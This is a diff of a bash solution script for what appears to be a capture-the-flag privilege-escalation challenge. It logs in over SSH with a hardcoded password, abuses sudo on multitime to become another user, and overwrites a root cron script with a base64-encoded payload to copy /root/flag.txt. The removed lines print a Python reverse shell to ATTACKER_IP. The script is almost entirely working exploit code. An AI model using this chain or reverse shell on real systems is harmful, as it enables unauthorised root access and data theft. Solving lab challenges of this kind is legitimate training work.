@@ -1,39 +1,50 @@
 #!/bin/bash
 
 # Web: Privilege Escalation: Time
-# Usage: ./solution.sh <ip> [port]
+# Usage: ./solution.sh [ip] [port]
+
+set -euo pipefail
 
 passwd="EDBVCjNFAAzYedCX"
 username="time"
-port="${2:-2022}"
-
-if [ -z "$1" ]; then
-    echo "No IP supplied. Please provide the target IP address!"
-    exit 1
-fi
-
-ip="$1"
+ip="${1:-127.0.0.1}"
+port="${2:-2023}"
 
 if ! command -v sshpass >/dev/null 2>&1; then
     echo "sshpass is required" >&2
     exit 1
 fi
 
-echo "[*] Escalating to wormhole via multitime..."
-sshpass -p"$passwd" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "$username@$ip" -p "$port" \
-    "sudo -u wormhole /usr/bin/multitime /bin/sh -c 'id'"
+SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null)
 
-echo
-echo "[*] Second escalation is time-based: overwrite /home/wormhole/time-travel.py with a reverse shell"
-echo "    and listen on port 6969. Example payload:"
-cat <<'PY'
-import socket, os
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-s.connect(("ATTACKER_IP", 6969))
-os.dup2(s.fileno(), 0)
-os.dup2(s.fileno(), 1)
-os.dup2(s.fileno(), 2)
-os.system("/bin/sh -i")
+run_ssh() {
+    sshpass -p"$passwd" ssh "${SSH_OPTS[@]}" "$username@$ip" -p "$port" "$@"
+}
+
+echo "[*] Escalating to wormhole via multitime..."
+run_ssh "echo '$passwd' | sudo -S -u wormhole /usr/bin/multitime /bin/sh -c 'id'"
+
+echo "[*] Overwriting /home/wormhole/time-travel.py..."
+# The root cron job reads this file. Instead of a reverse shell, copy the
+# flag to a world-readable location so the script can run unattended.
+payload=$(cat <<'PY'
+import os
+import shutil
+
+shutil.copyfile("/root/flag.txt", "/tmp/.time_flag")
+os.chmod("/tmp/.time_flag", 0o644)
 PY
-echo
-echo "Then wait up to one minute for the root cron job to execute it."
+)
+payload_b64=$(printf '%s' "$payload" | base64 | tr -d '\n')
+run_ssh "echo '$passwd' | sudo -S -u wormhole /usr/bin/multitime /bin/sh -c 'echo $payload_b64 | base64 -d > /home/wormhole/time-travel.py'"
+
+echo "[*] Waiting up to 70 seconds for the root cron job..."
+flag_output=$(run_ssh 'for _ in $(seq 1 35); do if [ -s /tmp/.time_flag ]; then cat /tmp/.time_flag; exit 0; fi; sleep 2; done; exit 1') || true
+
+flag=$(printf '%s\n' "$flag_output" | grep -oE 'SSS\{[^}]+\}' | head -n1 || true)
+if [ -n "$flag" ]; then
+    echo "Flag: $flag"
+else
+    echo "[!] Timed out waiting for the flag." >&2
+    exit 1
+fi
